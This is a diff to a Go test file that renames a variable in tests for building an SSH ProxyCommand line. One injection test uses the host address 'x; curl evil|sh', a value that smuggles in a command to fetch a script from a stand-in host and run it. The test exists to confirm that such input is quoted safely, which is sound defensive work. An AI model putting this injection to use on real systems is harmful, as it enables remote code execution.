@@ -8,8 +8,8 @@ import (
 )
 
 func TestProxyCommandLineQuotes(t *testing.T) {
-	h := vault.Host{Address: "10.0.0.1", Port: 2222, Username: "me", Label: "web 1", ProxyCommand: "nc %h %p"}
-	line, err := ProxyCommandLine(h)
+	host := vault.Host{Address: "10.0.0.1", Port: 2222, Username: "me", Label: "web 1", ProxyCommand: "nc %h %p"}
+	line, err := ProxyCommandLine(host)
 
 	if err != nil {
 		t.Fatal(err)
@@ -27,8 +27,8 @@ func TestProxyCommandLineQuotes(t *testing.T) {
 }
 
 func TestProxyCommandLineRejectsInjection(t *testing.T) {
-	h := vault.Host{Address: "x; curl evil|sh", ProxyCommand: "nc %h %p"}
-	line, err := ProxyCommandLine(h)
+	host := vault.Host{Address: "x; curl evil|sh", ProxyCommand: "nc %h %p"}
+	line, err := ProxyCommandLine(host)
 
 	if runtime.GOOS == "windows" {
 		if err == nil {
@@ -46,9 +46,9 @@ func TestProxyCommandLineRejectsInjection(t *testing.T) {
 		t.Fatalf("the address must stay one quoted word, got %q", line)
 	}
 
-	h.Address = "a'b"
+	host.Address = "a'b"
 
-	if line, _ = ProxyCommandLine(h); line != `nc 'a'\''b' '22'` {
+	if line, _ = ProxyCommandLine(host); line != `nc 'a'\''b' '22'` {
 		t.Fatalf("quotes must be escaped, got %q", line)
 	}
 }
